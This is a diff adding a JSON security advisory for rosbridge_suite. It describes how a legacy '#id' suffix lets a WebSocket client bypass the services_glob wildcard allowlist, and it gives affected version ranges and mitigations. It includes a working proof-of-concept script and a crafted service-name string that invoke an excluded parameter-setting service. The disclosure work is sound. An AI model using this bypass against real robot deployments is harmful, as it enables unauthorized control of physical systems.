@@ -1,0 +1,380 @@
+{
+  "schema_version": "1.6.0",
+  "id": "GHSA-qg24-mmpr-389h",
+  "modified": "2026-12-04T13:30:38Z",
+  "published": "2026-12-04T13:30:38Z",
+  "summary": "rosbridge call_service can bypass wildcard services_glob through a legacy #id suffix",
+  "details": "### Summary\r\n\r\nThe rosbridge `call_service` capability checks the client-supplied `service` string against `services_glob`, then removes a legacy `#id` suffix before creating the ROS service client. A WebSocket client can therefore construct a string that matches an allowed wildcard while causing rosbridge to call a different ROS service.\r\n\r\nThis was reproduced with rosbridge_suite 4.2.1 on ROS 2 Lyrical. In the test configuration, a direct call to `/robot/controller/set_parameters` was rejected, but `/robot/controller/set_parameters#probe/get_parameters` passed a getter-only wildcard and invoked the setter. The call changed a Boolean parameter from `false` to `true`.\r\n\r\nThe affected deployment uses a wildcard `services_glob` whose trailing portion can be placed after `#`, and the rosbridge process has ROS graph permission to call the service named before `#`.\r\n\r\n### Details\r\n\r\nAt commit [`ae4d7f8c08408cc6c7430425c2c0eebd3e225ed8`](https://github.com/RobotWebTools/rosbridge_suite/commit/ae4d7f8c08408cc6c7430425c2c0eebd3e225ed8), [`call_service()` lines 94–131](https://github.com/RobotWebTools/rosbridge_suite/blob/ae4d7f8c08408cc6c7430425c2c0eebd3e225ed8/rosbridge_library/src/rosbridge_library/capabilities/call_service.py#L94-L131) apply `fnmatch` to the original `service` value and later pass `trim_servicename(service)` to `ServiceCaller`:\r\n\r\n```python\r\nif self.services_glob is not None:\r\n    for glob in self.services_glob:\r\n        if fnmatch.fnmatch(service, glob):\r\n            match = True\r\n            break\r\n\r\nServiceCaller(\r\n    trim_servicename(service),\r\n    args,\r\n    timeout,\r\n    s_cb,\r\n    e_cb,\r\n    self.protocol.node_handle,\r\n).run()\r\n```\r\n\r\n[`trim_servicename()` lines 166–169](https://github.com/RobotWebTools/rosbridge_suite/blob/ae4d7f8c08408cc6c7430425c2c0eebd3e225ed8/rosbridge_library/src/rosbridge_library/capabilities/call_service.py#L166-L169) remove the first `#` and the remaining suffix:\r\n\r\n```python\r\ndef trim_servicename(service: str) -> str:\r\n    if \"#\" in service:\r\n        return service[: service.find(\"#\")]\r\n    return service\r\n```\r\n\r\nThe [rosbridge protocol specification](https://github.com/RobotWebTools/rosbridge_suite/blob/ae4d7f8c08408cc6c7430425c2c0eebd3e225ed8/ROSBRIDGE_PROTOCOL.md#L458-L467) defines `service` as the service name and provides a separate `id` field. The implementation retains the embedded `service#id` form for backward compatibility.\r\n\r\nFor the tested allowlist:\r\n\r\n```yaml\r\nservices_glob:\r\n  - /robot/*/get_parameters\r\n```\r\n\r\nthe string `/robot/controller/set_parameters#probe/get_parameters` matches the wildcard. The name used for the ROS call becomes `/robot/controller/set_parameters` after suffix removal. The authorization decision and the service invocation consequently refer to different names.\r\n\r\nAn exact entry such as `/robot/controller/get_parameters` does not match this construction. The target service must also be available to the rosbridge process. In an SROS2 `Enforce` comparison, a rosbridge enclave with getter and setter permissions reproduced the behavior, while a getter-only enclave prevented creation of the setter client.\r\n\r\nThe legacy suffix handling was introduced in [commit `06af4b0`](https://github.com/RobotWebTools/rosbridge_suite/commit/06af4b00d1733adf3fdabc21b00e8f368ff641d7). The service glob check was added in [commit `630e566`](https://github.com/RobotWebTools/rosbridge_suite/commit/630e5669d213ebe9eb3331408fb5eb12e382ea66), first included in release 0.7.17. The vulnerable ordering remains in 4.2.1 and the current `ros2` branch source. Runtime reproduction was performed on 4.2.1.\r\n\r\n[GHSA-gw49-rmg5-6f5f](https://github.com/RobotWebTools/rosbridge_suite/security/advisories/GHSA-gw49-rmg5-6f5f) concerns the empty-list behavior of `params_glob` and lists 4.2.1 as patched. [Issue #897](https://github.com/RobotWebTools/rosbridge_suite/issues/897) and [issue #1113](https://github.com/RobotWebTools/rosbridge_suite/issues/1113) concern automatic addition of `/rosapi/*` to `services_glob`. The behavior reported here follows the separate `call_service` path and reproduces on 4.2.1.\r\n\r\nA consistent authorization decision can be obtained by canonicalizing the service name before applying `services_glob`, then using that same canonical value for `ServiceCaller`. Operators can reduce exposure by using exact service entries or restricting the rosbridge enclave to the same services exposed through the WebSocket interface.\r\n\r\n### Proof of concept\r\n\r\n### Environment\r\n\r\n| Component | Tested value |\r\n|---|---|\r\n| Operating system | Ubuntu 26.04.1 LTS |\r\n| ROS 2 | Lyrical |\r\n| rosbridge_server | 4.2.1-1resolute.20260915.083650 |\r\n| rmw_cyclonedds_cpp | 4.1.5 |\r\n| rclpy | 10.0.11 |\r\n| Python | 3.14.4 |\r\n| websockets | 15.0.1 |\r\n\r\nThe test does not require `rosapi`.\r\n\r\n### 1. Create `controller.py`\r\n\r\n```python\r\n#!/usr/bin/env python3\r\nimport rclpy\r\nfrom rclpy.node import Node\r\n\r\n\r\ndef main() -> None:\r\n    rclpy.init()\r\n    node = Node(\"controller\", namespace=\"/robot\")\r\n    node.declare_parameter(\"mode\", False)\r\n    try:\r\n        rclpy.spin(node)\r\n    finally:\r\n        node.destroy_node()\r\n        if rclpy.ok():\r\n            rclpy.shutdown()\r\n\r\n\r\nif __name__ == \"__main__\":\r\n    main()\r\n```\r\n\r\n### 2. Create `rosbridge.yaml`\r\n\r\n```yaml\r\n/**:\r\n  ros__parameters:\r\n    port: 9090\r\n    address: \"127.0.0.1\"\r\n    services_glob: \"['/robot/*/get_parameters']\"\r\n    params_glob: \"[]\"\r\n    topics_pub_glob: \"[]\"\r\n    topics_sub_glob: \"[]\"\r\n    actions_glob: \"[]\"\r\n```\r\n\r\nThe empty parameter, topic, and action globs prevent those WebSocket operations from providing another write path.\r\n\r\n### 3. Create `probe.py`\r\n\r\n```python\r\n#!/usr/bin/env python3\r\nimport json\r\n\r\nfrom websockets.sync.client import connect\r\n\r\n\r\nGETTER = \"/robot/controller/get_parameters\"\r\nSETTER = \"/robot/controller/set_parameters\"\r\nSET_ARGUMENTS = {\r\n    \"parameters\": [\r\n        {\r\n            \"name\": \"mode\",\r\n            \"value\": {\"type\": 1, \"bool_value\": True},\r\n        }\r\n    ]\r\n}\r\n\r\n\r\ndef call(websocket, service: str, arguments: dict, request_id: str) -> dict:\r\n    websocket.send(\r\n        json.dumps(\r\n            {\r\n                \"op\": \"call_service\",\r\n                \"id\": request_id,\r\n                \"service\": service,\r\n                \"args\": arguments,\r\n            }\r\n        )\r\n    )\r\n    try:\r\n        return json.loads(websocket.recv(timeout=4))\r\n    except TimeoutError:\r\n        return {\"timeout\": True}\r\n\r\n\r\ndef main() -> None:\r\n    with connect(\"ws://127.0.0.1:9090\", open_timeout=5) as websocket:\r\n        results = {\r\n            \"before\": call(websocket, GETTER, {\"names\": [\"mode\"]}, \"before\"),\r\n            \"direct\": call(websocket, SETTER, SET_ARGUMENTS, \"direct\"),\r\n            \"crafted\": call(\r\n                websocket,\r\n                SETTER + \"#probe/get_parameters\",\r\n                SET_ARGUMENTS,\r\n                \"suffix\",\r\n            ),\r\n            \"after\": call(websocket, GETTER, {\"names\": [\"mode\"]}, \"after\"),\r\n        }\r\n    print(json.dumps(results, indent=2))\r\n\r\n\r\nif __name__ == \"__main__\":\r\n    main()\r\n```\r\n\r\n### 4. Start the target node\r\n\r\n```bash\r\nsource /opt/ros/lyrical/setup.bash\r\nRMW_IMPLEMENTATION=rmw_cyclonedds_cpp python3 controller.py\r\n```\r\n\r\n### 5. Start rosbridge in a second terminal\r\n\r\n```bash\r\nsource /opt/ros/lyrical/setup.bash\r\nRMW_IMPLEMENTATION=rmw_cyclonedds_cpp \\\r\n  ros2 run rosbridge_server rosbridge_websocket \\\r\n  --ros-args --params-file rosbridge.yaml\r\n```\r\n\r\n### 6. Run the WebSocket client in a third terminal\r\n\r\n```bash\r\npython3 -m venv .venv\r\n. .venv/bin/activate\r\npython -m pip install websockets==15.0.1\r\npython probe.py\r\n```\r\n\r\nThe observed sequence was:\r\n\r\n| Request | Result |\r\n|---|---|\r\n| `/robot/controller/get_parameters` | Allowed and returned `mode=false`. |\r\n| `/robot/controller/set_parameters` | Rejected by `services_glob`; the client timed out waiting for a service response. |\r\n| `/robot/controller/set_parameters#probe/get_parameters` | Accepted; the response contained `successful: true`. |\r\n| `/robot/controller/get_parameters` | Allowed and returned `mode=true`. |\r\n\r\nThe direct request produced:\r\n\r\n```text\r\nNo match found for service, cancelling service call for: /robot/controller/set_parameters\r\n```\r\n\r\nThe crafted request produced a successful response associated with the original client-supplied string:\r\n\r\n```json\r\n{\r\n  \"op\": \"service_response\",\r\n  \"service\": \"/robot/controller/set_parameters#probe/get_parameters\",\r\n  \"values\": {\"results\": [{\"successful\": true, \"reason\": \"\"}]},\r\n  \"result\": true,\r\n  \"id\": \"suffix\"\r\n}\r\n```\r\n\r\n\r\n### Impact\r\n\r\nA client that can reach the rosbridge WebSocket endpoint and use `call_service` can invoke a ROS service excluded by `services_glob` when all of the following conditions hold:\r\n\r\n1. The configured wildcard can be satisfied by text placed after a `#` character.\r\n2. The service name before `#` is present in the ROS graph.\r\n3. The rosbridge process or its SROS2 enclave is permitted to call that service.\r\n\r\nThe bypass can expose the responses or state-changing behavior of services available to the rosbridge process but intentionally omitted from the WebSocket allowlist. The reproduced effect was an unauthorized parameter change. The effect in another deployment depends on the excluded services reachable under the matching namespace.\r\n\r\nDeployments that use exact service entries, or enforce the same restriction in the rosbridge process's DDS permissions, are not affected by the demonstrated construction.",
+  "affected": [
+    {
+      "package": {
+        "ecosystem": "ROS:rolling",
+        "name": "rosapi"
+      },
+      "ranges": [
+        {
+          "type": "ECOSYSTEM",
+          "events": [
+            {
+              "introduced": "4.0.0"
+            },
+            {
+              "fixed": "4.3.0"
+            }
+          ]
+        },
+        {
+          "type": "ECOSYSTEM",
+          "events": [
+            {
+              "introduced": "3.0.0"
+            },
+            {
+              "fixed": "3.4.0"
+            }
+          ]
+        },
+        {
+          "type": "ECOSYSTEM",
+          "events": [
+            {
+              "introduced": "2.1.0"
+            },
+            {
+              "fixed": "2.8.0"
+            }
+          ]
+        },
+        {
+          "type": "ECOSYSTEM",
+          "events": [
+            {
+              "introduced": "0"
+            },
+            {
+              "fixed": "2.0.9"
+            }
+          ]
+        }
+      ]
+    },
+    {
+      "package": {
+        "ecosystem": "ROS:rolling",
+        "name": "rosapi_msgs"
+      },
+      "ranges": [
+        {
+          "type": "ECOSYSTEM",
+          "events": [
+            {
+              "introduced": "4.0.0"
+            },
+            {
+              "fixed": "4.3.0"
+            }
+          ]
+        },
+        {
+          "type": "ECOSYSTEM",
+          "events": [
+            {
+              "introduced": "3.0.0"
+            },
+            {
+              "fixed": "3.4.0"
+            }
+          ]
+        },
+        {
+          "type": "ECOSYSTEM",
+          "events": [
+            {
+              "introduced": "2.1.0"
+            },
+            {
+              "fixed": "2.8.0"
+            }
+          ]
+        },
+        {
+          "type": "ECOSYSTEM",
+          "events": [
+            {
+              "introduced": "0"
+            },
+            {
+              "fixed": "2.0.9"
+            }
+          ]
+        }
+      ]
+    },
+    {
+      "package": {
+        "ecosystem": "ROS:rolling",
+        "name": "rosbridge_library"
+      },
+      "ranges": [
+        {
+          "type": "ECOSYSTEM",
+          "events": [
+            {
+              "introduced": "4.0.0"
+            },
+            {
+              "fixed": "4.3.0"
+            }
+          ]
+        },
+        {
+          "type": "ECOSYSTEM",
+          "events": [
+            {
+              "introduced": "3.0.0"
+            },
+            {
+              "fixed": "3.4.0"
+            }
+          ]
+        },
+        {
+          "type": "ECOSYSTEM",
+          "events": [
+            {
+              "introduced": "2.1.0"
+            },
+            {
+              "fixed": "2.8.0"
+            }
+          ]
+        },
+        {
+          "type": "ECOSYSTEM",
+          "events": [
+            {
+              "introduced": "0"
+            },
+            {
+              "fixed": "2.0.9"
+            }
+          ]
+        }
+      ]
+    },
+    {
+      "package": {
+        "ecosystem": "ROS:rolling",
+        "name": "rosbridge_msgs"
+      },
+      "ranges": [
+        {
+          "type": "ECOSYSTEM",
+          "events": [
+            {
+              "introduced": "4.0.0"
+            },
+            {
+              "fixed": "4.3.0"
+            }
+          ]
+        },
+        {
+          "type": "ECOSYSTEM",
+          "events": [
+            {
+              "introduced": "3.0.0"
+            },
+            {
+              "fixed": "3.4.0"
+            }
+          ]
+        },
+        {
+          "type": "ECOSYSTEM",
+          "events": [
+            {
+              "introduced": "2.1.0"
+            },
+            {
+              "fixed": "2.8.0"
+            }
+          ]
+        },
+        {
+          "type": "ECOSYSTEM",
+          "events": [
+            {
+              "introduced": "0"
+            },
+            {
+              "fixed": "2.0.9"
+            }
+          ]
+        }
+      ]
+    },
+    {
+      "package": {
+        "ecosystem": "ROS:rolling",
+        "name": "rosbridge_server"
+      },
+      "ranges": [
+        {
+          "type": "ECOSYSTEM",
+          "events": [
+            {
+              "introduced": "4.0.0"
+            },
+            {
+              "fixed": "4.3.0"
+            }
+          ]
+        },
+        {
+          "type": "ECOSYSTEM",
+          "events": [
+            {
+              "introduced": "3.0.0"
+            },
+            {
+              "fixed": "3.4.0"
+            }
+          ]
+        },
+        {
+          "type": "ECOSYSTEM",
+          "events": [
+            {
+              "introduced": "2.1.0"
+            },
+            {
+              "fixed": "2.8.0"
+            }
+          ]
+        },
+        {
+          "type": "ECOSYSTEM",
+          "events": [
+            {
+              "introduced": "0"
+            },
+            {
+              "fixed": "2.0.9"
+            }
+          ]
+        }
+      ]
+    },
+    {
+      "package": {
+        "ecosystem": "ROS:rolling",
+        "name": "rosbridge_suite"
+      },
+      "ranges": [
+        {
+          "type": "ECOSYSTEM",
+          "events": [
+            {
+              "introduced": "4.0.0"
+            },
+            {
+              "fixed": "4.3.0"
+            }
+          ]
+        },
+        {
+          "type": "ECOSYSTEM",
+          "events": [
+            {
+              "introduced": "3.0.0"
+            },
+            {
+              "fixed": "3.4.0"
+            }
+          ]
+        },
+        {
+          "type": "ECOSYSTEM",
+          "events": [
+            {
+              "introduced": "2.1.0"
+            },
+            {
+              "fixed": "2.8.0"
+            }
+          ]
+        },
+        {
+          "type": "ECOSYSTEM",
+          "events": [
+            {
+              "introduced": "0"
+            },
+            {
+              "fixed": "2.0.9"
+            }
+          ]
+        }
+      ]
+    },
+    {
+      "package": {
+        "ecosystem": "ROS:rolling",
+        "name": "rosbridge_test_msgs"
+      },
+      "ranges": [
+        {
+          "type": "ECOSYSTEM",
+          "events": [
+            {
+              "introduced": "4.0.0"
+            },
+            {
+              "fixed": "4.3.0"
+            }
+          ]
+        },
+        {
+          "type": "ECOSYSTEM",
+          "events": [
+            {
+              "introduced": "3.0.0"
+            },
+            {
+              "fixed": "3.4.0"
+            }
+          ]
+        },
+        {
+          "type": "ECOSYSTEM",
+          "events": [
+            {
+              "introduced": "2.1.0"
+            },
+            {
+              "fixed": "2.8.0"
+            }
+          ]
+        },
+        {
+          "type": "ECOSYSTEM",
+          "events": [
+            {
+              "introduced": "0"
+            },
+            {
+              "fixed": "2.0.9"
+            }
+          ]
+        }
+      ]
+    }
+  ],
+  "references": [
+    {
+      "type": "ADVISORY",
+      "url": "https://github.com/RobotWebTools/rosbridge_suite/security/advisories/GHSA-qg24-mmpr-389h"
+    }
+  ]
+}
